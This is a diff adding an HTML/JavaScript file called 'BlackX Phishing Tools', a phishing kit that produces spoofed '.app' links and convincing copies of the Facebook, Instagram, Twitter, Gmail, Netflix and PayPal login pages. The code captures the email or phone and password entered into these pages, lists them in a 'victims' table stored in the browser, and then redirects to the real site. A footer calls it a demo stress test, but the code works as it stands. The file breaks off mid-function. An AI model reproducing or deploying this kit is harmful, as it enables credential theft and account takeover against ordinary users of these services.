@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BlackX Phishing Tools</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background-color: black;
+            color: red;
+            font-family: 'Courier New', monospace;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            border: 2px solid red;
+            border-radius: 10px;
+            padding: 20px;
+            box-shadow: 0 0 20px rgba(255,0,0,0.5);
+        }
+        h1 {
+            text-align: center;
+            font-size: 3rem;
+            text-shadow: 0 0 5px red;
+            margin-bottom: 20px;
+        }
+        .sub {
+            text-align: center;
+            margin-bottom: 30px;
+            font-style: italic;
+        }
+        .flex-row {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 20px;
+            justify-content: space-between;
+        }
+        .panel {
+            background: #111;
+            border: 1px solid red;
+            border-radius: 8px;
+            padding: 15px;
+            flex: 1;
+            min-width: 250px;
+        }
+        .panel h2 {
+            border-bottom: 1px solid red;
+            margin-bottom: 15px;
+            font-size: 1.5rem;
+        }
+        select, button, input {
+            background: black;
+            color: red;
+            border: 1px solid red;
+            padding: 8px 12px;
+            font-family: monospace;
+            font-size: 1rem;
+            margin: 5px 0;
+            cursor: pointer;
+        }
+        button:hover {
+            background: red;
+            color: black;
+        }
+        .generated-link {
+            background: #200;
+            padding: 10px;
+            margin: 10px 0;
+            word-break: break-all;
+            border-left: 4px solid red;
+        }
+        .victims-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 20px;
+        }
+        .victims-table th, .victims-table td {
+            border: 1px solid red;
+            padding: 8px;
+            text-align: left;
+        }
+        .victims-table th {
+            background: #300;
+        }
+        .clear-btn {
+            margin-top: 10px;
+            background: #500;
+        }
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            font-size: 0.8rem;
+            opacity: 0.7;
+        }
+        /* official-like styles inside preview container */
+        .official-fake {
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+        }
+        .official-fake input, .official-fake button {
+            font-family: inherit;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>🔥 BLACKX PHISHING TOOLS 🔥</h1>
+    <div class="sub">[ Ω_TRACE_PERSIST ] | .app domain spoofing | capture panel</div>
+
+    <div class="flex-row">
+        <div class="panel">
+            <h2>📡 GENERATE PHISHING LINK (.app domain)</h2>
+            <label>Select target platform:</label>
+            <select id="platformSelect">
+                <option value="Facebook">📘 Facebook</option>
+                <option value="Snapchat">👻 Snapchat</option>
+                <option value="Twitter">🐦 Twitter</option>
+                <option value="TikTok">🎵 TikTok</option>
+                <option value="Instagram">📸 Instagram</option>
+                <option value="YouTube">▶️ YouTube</option>
+                <option value="Call of Duty">🎮 Call of Duty</option>
+                <option value="Free Fire">🔥 Free Fire</option>
+                <option value="Gmail">📧 Gmail</option>
+                <option value="PayPal">💲 PayPal</option>
+                <option value="Netflix">📺 Netflix</option>
+            </select>
+            <button id="generateBtn">⚡ GENERATE PHISHING LINK</button>
+            <div class="generated-link" id="phishLinkDisplay">No link generated yet.</div>
+            <p style="font-size:0.8rem;">* The link appears as a .app domain. Clicking it opens the fake login page (demo).</p>
+        </div>
+
+        <div class="panel">
+            <h2>🎭 FAKE LOGIN PAGE (official look)</h2>
+            <div id="fakeLoginContainer">
+                <p>Select a platform and generate link first.</p>
+            </div>
+        </div>
+
+        <div class="panel">
+            <h2>👥 VICTIMS DETAILS</h2>
+            <button id="refreshVictimsBtn" style="background:#300;">REFRESH LIST</button>
+            <div style="max-height: 300px; overflow-y: auto;">
+                <table class="victims-table" id="victimsTable">
+                    <thead><tr><th>Platform</th><th>Email/Phone</th><th>Password</th><th>Timestamp</th></tr></thead>
+                    <tbody id="victimsBody"><tr><td colspan="4">No victims yet.</td></tr></tbody>
+                </table>
+            </div>
+            <button id="clearVictimsBtn" class="clear-btn">🗑️ CLEAR ALL VICTIMS</button>
+        </div>
+    </div>
+    <footer>⚠️ STRESS TEST SIMULATION — fake .app domain for demonstration only. Credentials stored locally.</footer>
+</div>
+
+<script>
+    let victims = [];
+    let currentPlatform = "Facebook";
+    let currentRedirect = "https://www.facebook.com";
+
+    function loadVictims() {
+        const stored = localStorage.getItem("blackx_victims");
+        victims = stored ? JSON.parse(stored) : [];
+        renderVictimsTable();
+    }
+    function saveVictims() {
+        localStorage.setItem("blackx_victims", JSON.stringify(victims));
+        renderVictimsTable();
+    }
+    function renderVictimsTable() {
+        const tbody = document.getElementById("victimsBody");
+        if(!tbody) return;
+        if(victims.length === 0) {
+            tbody.innerHTML = '<tr><td colspan="4">No victims yet.</td></tr>';
+            return;
+        }
+        let html = "";
+        victims.forEach(v => {
+            html += `<tr><td>${escapeHtml(v.platform)}</td><td>${escapeHtml(v.identifier)}</td><td>${escapeHtml(v.password)}</td><td>${escapeHtml(v.timestamp)}</td></tr>`;
+        });
+        tbody.innerHTML = html;
+    }
+    function escapeHtml(str) {
+        if(!str) return "";
+        return str.replace(/[&<>]/g, function(m) {
+            if(m === '&') return '&amp;';
+            if(m === '<') return '&lt;';
+            if(m === '>') return '&gt;';
+            return m;
+        });
+    }
+    function addVictim(platform, identifier, password) {
+        victims.unshift({ platform, identifier, password, timestamp: new Date().toISOString() });
+        saveVictims();
+    }
+
+    // Official look HTML for each platform (unchanged, high fidelity)
+    function getOfficialLookHTML(platform) {
+        const baseStyle = "margin:0 auto; max-width:400px; background:white; border-radius:8px; padding:24px; box-shadow:0 2px 10px rgba(0,0,0,0.1); font-family:sans-serif;";
+        switch(platform) {
+            case "Facebook":
+                return `<div style="${baseStyle}; text-align:center;">
+                            <div style="font-size:40px; color:#1877f2; font-weight:bold; margin-bottom:20px;">f</div>
+                            <form id="fakeLoginForm">
+                                <input type="text" id="phish_user" placeholder="Email or phone number" style="width:100%; padding:14px; margin:8px 0; border:1px solid #dddfe2; border-radius:6px;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:14px; margin:8px 0; border:1px solid #dddfe2; border-radius:6px;" required>
+                                <button type="submit" style="width:100%; background:#1877f2; color:white; padding:12px; border:none; border-radius:6px; font-weight:bold;">Log In</button>
+                            </form>
+                            <div style="margin-top:15px;"><a href="#" style="color:#1877f2;">Forgot password?</a></div>
+                         </div>`;
+            case "Instagram":
+                return `<div style="${baseStyle}; text-align:center;">
+                            <div style="font-size:32px; font-family:'Billabong',cursive; margin-bottom:20px;">Instagram</div>
+                            <form id="fakeLoginForm">
+                                <input type="text" id="phish_user" placeholder="Phone number, username, or email" style="width:100%; padding:12px; margin:6px 0; background:#fafafa; border:1px solid #dbdbdb; border-radius:4px;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:12px; margin:6px 0; background:#fafafa; border:1px solid #dbdbdb; border-radius:4px;" required>
+                                <button type="submit" style="width:100%; background:#0095f6; color:white; padding:8px; border:none; border-radius:8px;">Log In</button>
+                            </form>
+                         </div>`;
+            case "Twitter":
+                return `<div style="${baseStyle}; text-align:center;">
+                            <div style="font-size:30px; color:#1da1f2;">🐦 Twitter</div>
+                            <form id="fakeLoginForm">
+                                <input type="text" id="phish_user" placeholder="Phone, email, or username" style="width:100%; padding:12px; margin:8px 0; border:1px solid #e1e8ed; border-radius:20px;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:12px; margin:8px 0; border:1px solid #e1e8ed; border-radius:20px;" required>
+                                <button type="submit" style="width:100%; background:#1da1f2; color:white; padding:10px; border:none; border-radius:30px;">Log in</button>
+                            </form>
+                         </div>`;
+            case "Gmail":
+                return `<div style="${baseStyle}; text-align:center;">
+                            <div style="font-size:28px; color:#4285f4;">G</div>
+                            <h3 style="color:#202124;">Sign in</h3>
+                            <form id="fakeLoginForm">
+                                <input type="email" id="phish_user" placeholder="Email or phone" style="width:100%; padding:12px; margin:10px 0; border:1px solid #dadce0; border-radius:4px;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:12px; margin:10px 0; border:1px solid #dadce0; border-radius:4px;" required>
+                                <button type="submit" style="background:#1a73e8; color:white; padding:12px 24px; border:none; border-radius:4px;">Next</button>
+                            </form>
+                         </div>`;
+            case "Netflix":
+                return `<div style="${baseStyle}; background:#000; color:#fff; text-align:center;">
+                            <div style="font-size:32px; color:#e50914;">NETFLIX</div>
+                            <form id="fakeLoginForm">
+                                <input type="text" id="phish_user" placeholder="Email or phone number" style="width:100%; padding:12px; margin:8px 0; background:#333; border:none; color:white;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:12px; margin:8px 0; background:#333; border:none; color:white;" required>
+                                <button type="submit" style="width:100%; background:#e50914; color:white; padding:12px; border:none;">Sign In</button>
+                            </form>
+                         </div>`;
+            case "PayPal":
+                return `<div style="${baseStyle}; text-align:center;">
+                            <div style="font-size:28px; color:#003087;">PayPal</div>
+                            <form id="fakeLoginForm">
+                                <input type="email" id="phish_user" placeholder="Email address" style="width:100%; padding:12px; margin:8px 0; border:1px solid #ccc; border-radius:4px;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:12px; margin:8px 0; border:1px solid #ccc; border-radius:4px;" required>
+                                <button type="submit" style="width:100%; background:#0070ba; color:white; padding:12px; border:none; border-radius:20px;">Log In</button>
+                            </form>
+                         </div>`;
+            default:
+                return `<div style="${baseStyle}; text-align:center;">
+                            <div style="font-size:24px; font-weight:bold;">${platform} Login</div>
+                            <form id="fakeLoginForm">
+                                <input type="text" id="phish_user" placeholder="Email or Username" style="width:100%; padding:12px; margin:8px 0; border:1px solid #ccc;" required>
+                                <input type="password" id="phish_pass" placeholder="Password" style="width:100%; padding:12px; margin:8px 0; border:1px solid #ccc;" required>
+                                <button type="submit" style="width:100%; background:#0077b5; color:white; padding:12px;">Sign In</button>
+                            </form>
+                         </div>`;
+        }
+    }
+
+    function updateFakeLoginPreview(platform) {
+        const container = document.getElementById("fakeLoginContainer");
+        if(!container) return;
+        const redirectMap = {
+            "Facebook":"https://www.facebook.com","Snapchat":"https://www.snapchat.com",
+            "Twitter":"https://twitter.com","TikTok":"https://www.tiktok.com",
+            "Instagram":"https://www.instagram.com","YouTube":"https://www.youtube.com",
+            "Call of Duty":"https://www.callofduty.com","Free Fire":"https://ff.garena.com",
+            "Gmail":"https://mail.google.com","PayPal":"https://www.paypal.com",
+            "Netflix":"https://www.netflix.com"
+        };
+        currentRedirect = redirectMap[platform] || "https://example.com";
+        container.innerHTML = getOfficialLookHTML(platform);
+        const form = document.getElementById("fakeLoginForm");
+        if(form) {
+            form.addEventListener("submit", function(e) {
+                e.preventDefault();
+                const username = document.getElementById("phish_user")?.value || "";
+                const password = document.getElementById("phish_pass")?.value || "";
+                if(username && password) {
+                    addVictim(currentPlatform, username, password);
+                    alert("[BlackX] Credentials captured! Redirecting to official site...");
+                    window.location.href = currentRedirect;
+                } else {
+                    alert("Please fill both fields.");
+                }
+            });
+        }
+    }
+
+    // Generate phishing link with .app domain spoofing
+    function generatePhishingLink(platform) {
+        // Fake .app domain base
+        const fakeDomain = "https://blackx-phish.app";
+        const token = btoa(platform + "_" + Date.now() + "_" + Math.random()).replace(/=/g, '');
+        // The link will show .app but actual navigation uses a local redirect with preserved parameters
+        const fakeUrl = `${fakeDomain}/login?platform=${encodeURIComponent(platform)}&token=${token}`;
+        // Store real action: we will intercept click and redirect to current page with same params
+        return { fakeUrl, realToken: token, platform };
+    }
+
+    function refreshLink() {
+        const platform = document.getElementById("platformSelect").value;
+        currentPlatform = platform;
+        const { fakeUrl, realToken } = generatePhishingLink(platform);
+        const displayDiv = document.getElementById("phishLinkDisplay");
+        displayDiv.innerHTML = `<a href="#" id="fakeLinkAnchor" style="color:red;">${fakeUrl}</a> <button id="copyLinkBtn" style="margin-left:10px;">COPY</button>`;
+        const anchor = document.getElementById("fakeLinkAnchor");
+        if(anchor) {
+            anchor.addEventListener("click", function(e) {
+                e.preventDefault();
+                // Simulate navigation to the fake .app domain by reloading current page with phishing parameters
+                const realUrl = new URL(window.location.href);
+                realUrl.searchParams.set("phish", realToken);
+                realUrl.searchParams.set("platform", platform);
+                window.location.href = realUrl.toString();
+            });
+        }
+        document.getElementById("copyLinkBtn").addEventListener("click", () => {
+            navigator.clipboard.writeText(fakeUrl);
+            alert("Phishing link with .app domain copied to clipboard!");
+        });
+        updateFakeLoginPreview(platform);
+    }
+
+    function checkForPhishingParam() {
+        const urlParams = new URLSearchParams(window.location.search);
+        const phishToken = urlParams.get('phish');
+        const platformParam = urlParams.get('platform');
+        if(phishToken && platformParam) {
+            currentPlatform = platformParam;
+            const redirectMap = {
+                "Facebook":"https://www.facebook.com","Snapchat":"https://www.snapchat.com",
+                "Twitter":"https://twitter.com","TikTok":"https://www.tiktok.com",
+                "Instagram":"https://www.instagram.com","YouTube":"https://www.youtube.com",
+                "Call of Duty":"https://www.callofduty.com","Free Fire":"https://ff.garena.com",
+                "Gmail":"https://mail.google.com","PayPal":"https://www.paypal.com",
+                "Netflix":"https://www.netflix.com"
+            };
+            currentRedirect = redirectMap[platformParam] || "https://example.com";
+            const container = document.getElementById("fakeLoginContainer");
+            if(container) {
+                container.innerHTML = getOfficialLookHTML(platformParam);
+                const form = document.getElementById("fakeLoginForm");
+                if(form) {
+                    form.addEventListener("submit", function(e) {
+                        e.preventDefault();
+                        const username = document.getElementById("phish_user")?.value || "";
+                        const password = document.getElementById("phish_pass")?.value || "";
+                        if(username && password) {
+                            addVictim(platformParam, username, password);
+                            alert("Credentials captured. Redirecting to official site...");
+                            window.location.href = currentRedirect;
+                        } else alert("Please fill fields.");
+                    });
+                }
+            }
+            const displayDiv = document.getElementById("phishLinkDisplay");
+            if(displayDiv) {
+                displayDiv.innerH
